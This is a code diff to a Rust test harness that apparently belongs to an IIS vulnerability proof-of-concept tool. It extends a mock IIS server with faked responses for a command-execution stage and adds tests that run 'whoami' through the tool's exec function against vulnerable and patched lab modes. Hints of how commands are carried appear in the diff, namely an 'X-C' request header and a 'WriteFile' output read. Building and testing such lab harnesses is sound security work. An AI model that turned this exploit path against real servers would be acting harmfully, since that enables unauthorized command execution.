@@ -57,7 +57,7 @@ async fn handle(mut stream: TcpStream, mode: &str) -> Result<()> {
         .and_then(|line| line.split_whitespace().nth(1))
         .unwrap_or("/")
         .to_owned();
-    let (status, headers, body) = reply(mode, &target);
+    let (status, headers, body) = reply(mode, &target, &request);
     let mut out = format!("HTTP/1.1 {status}\r\n");
     for (name, value) in headers {
         out.push_str(&format!("{name}: {value}\r\n"));
@@ -70,9 +70,15 @@ async fn handle(mut stream: TcpStream, mode: &str) -> Result<()> {
     Ok(())
 }
 
-fn reply(mode: &str, target: &str) -> (&'static str, Vec<(&'static str, String)>, String) {
+fn reply(
+    mode: &str,
+    target: &str,
+    request: &str,
+) -> (&'static str, Vec<(&'static str, String)>, String) {
     let injection = target.contains(INJECT_MARK);
     let special = injection || target.contains(TOKEN_MARK) || target.contains("/...");
+    let read_output = target.contains("r.WriteFile");
+    let spawn = request.to_ascii_lowercase().contains("\r\nx-c:");
     match mode {
         "core" => (
             "200 OK",
@@ -105,6 +111,26 @@ fn reply(mode: &str, target: &str) -> (&'static str, Vec<(&'static str, String)>
                 ("X-AspNet-Version", "4.0.30319".to_owned()),
             ],
             "Bad Request".into(),
+        ),
+        "vuln" if read_output => (
+            "200 OK",
+            vec![
+                ("Server", "Microsoft-IIS/10.0".to_owned()),
+                ("X-Powered-By", "ASP.NET".to_owned()),
+                ("X-AspNet-Version", "4.0.30319".to_owned()),
+                ("Content-Type", "text/plain".to_owned()),
+            ],
+            format!("{LAB_MACHINE}\\tester\r\nNEMESIIS-END"),
+        ),
+        "vuln" if spawn => (
+            "200 OK",
+            vec![
+                ("Server", "Microsoft-IIS/10.0".to_owned()),
+                ("X-Powered-By", "ASP.NET".to_owned()),
+                ("X-AspNet-Version", "4.0.30319".to_owned()),
+                ("Content-Type", "text/html".to_owned()),
+            ],
+            String::new(),
         ),
         "vuln" if injection => {
             let nonce = nonce_in(target);
@@ -186,6 +212,7 @@ pub async fn self_check() -> Result<serde_json::Value> {
             host: "127.0.0.1".into(),
             ip: "127.0.0.1".parse()?,
             port,
+            explicit_port: Some(port),
             insecure: false,
             fallback: false,
             timeout: Duration::from_secs(5),
@@ -221,7 +248,8 @@ pub async fn self_check() -> Result<serde_json::Value> {
 mod tests {
     use super::*;
     use crate::nemes_iis::poc::{
-        DEFAULT_DOTS, PocOptions, STATUS_BLOCKED, STATUS_CONFIRMED, STATUS_PATCHED, run_poc,
+        DEFAULT_DOTS, EXEC_CONFIRMED, PocOptions, STATUS_BLOCKED, STATUS_CONFIRMED, STATUS_PATCHED,
+        run_exec, run_poc,
     };
     use crate::nemes_iis::raw::Target;
     use std::net::IpAddr;
@@ -250,6 +278,7 @@ mod tests {
             host: "127.0.0.1".into(),
             ip: "127.0.0.1".parse::<IpAddr>().unwrap(),
             port,
+            explicit_port: Some(port),
             insecure: false,
             fallback: false,
             timeout: Duration::from_secs(5),
@@ -316,6 +345,45 @@ mod tests {
         let poc = run_poc(&target(port), "/", true, "LIKELY", &options()).await;
         assert_ne!(poc.status, STATUS_CONFIRMED);
         assert_eq!(poc.precheck.legacy_path, "接受");
+    }
+
+    #[tokio::test]
+    async fn vulnerable_lab_confirms_command_execution_end_to_end() {
+        let port = spawn("vuln").await;
+        let mut opts = options();
+        opts.read_delay_ms = 0;
+        opts.read_retries = 2;
+        let exec = run_exec(
+            &target(port),
+            "/default.aspx",
+            true,
+            "LIKELY",
+            &opts,
+            "whoami",
+        )
+        .await;
+        assert_eq!(exec.status, EXEC_CONFIRMED, "{}", exec.message);
+        assert!(exec.stdout.contains(LAB_MACHINE), "{}", exec.stdout);
+        assert!(exec.requests.len() >= 2);
+    }
+
+    #[tokio::test]
+    async fn patched_lab_does_not_confirm_command_execution() {
+        let port = spawn("patched").await;
+        let mut opts = options();
+        opts.read_delay_ms = 0;
+        opts.read_retries = 1;
+        let exec = run_exec(
+            &target(port),
+            "/default.aspx",
+            true,
+            "LIKELY",
+            &opts,
+            "whoami",
+        )
+        .await;
+        assert_ne!(exec.status, EXEC_CONFIRMED, "{}", exec.message);
+        assert!(!exec.stdout.contains(LAB_MACHINE));
     }
 
     #[test]
